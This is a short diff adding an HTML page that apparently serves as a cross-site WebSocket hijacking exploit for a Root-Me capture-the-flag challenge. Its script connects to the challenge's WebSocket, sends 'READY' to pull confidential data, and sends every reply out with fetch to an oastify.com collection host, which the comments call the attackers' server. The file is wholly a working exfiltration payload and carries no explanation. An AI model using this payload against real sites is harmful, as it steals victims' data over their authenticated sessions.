@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+websocket = new WebSocket('wss://ctf19.root-me.org')
+websocket.onopen = start
+websocket.onmessage = handleReply
+function start(event) {
+  websocket.send("READY"); //Send the message to retreive confidential information
+}
+function handleReply(event) {
+  //Exfiltrate the confidential information to attackers server
+  fetch('https://mpfnfoi7mwozzhb1me2ztugck3qvem2b.oastify.com/?'+event.data, {mode: 'no-cors'})
+}
+</script>
+</body>
+</html>
